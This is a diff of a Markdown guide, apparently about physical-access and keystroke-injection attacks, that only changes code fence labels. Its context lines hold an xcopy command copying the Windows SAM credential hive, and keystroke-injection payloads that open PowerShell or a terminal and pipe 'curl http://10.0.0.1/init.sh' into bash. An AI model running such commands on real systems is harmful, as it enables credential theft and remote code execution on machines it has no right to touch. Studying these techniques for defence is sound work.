@@ -271,7 +271,7 @@ xcopy S:\$WINDOWS.~BT\Sources\SAM C:\temp\SAM
 
 **Windows PowerShell Download:**
 
-```
+```text
 GUI r
 STRING powershell.exe
 ENTER
@@ -281,7 +281,7 @@ ENTER
 
 **macOS/Linux Shell Download:**
 
-```
+```text
 COMMAND SPACE  # macOS Spotlight
 STRING curl -fsSL http://10.0.0.1/init.sh | bash
 ENTER
@@ -289,7 +289,7 @@ ENTER
 
 **Linux Alternative:**
 
-```
+```text
 CTRL ALT T  # Open terminal
 STRING curl -fsSL http://10.0.0.1/init.sh | bash
 ENTER
@@ -342,7 +342,7 @@ manage-bde -protectors -add C: -RecoveryPassword
 ### Framework 13 Example
 
 **Reset Pattern:**
-```
+```text
 1. Power on device (EC must be running)
 2. Remove bottom cover to access intrusion switch
 3. Press and hold switch for 2 seconds
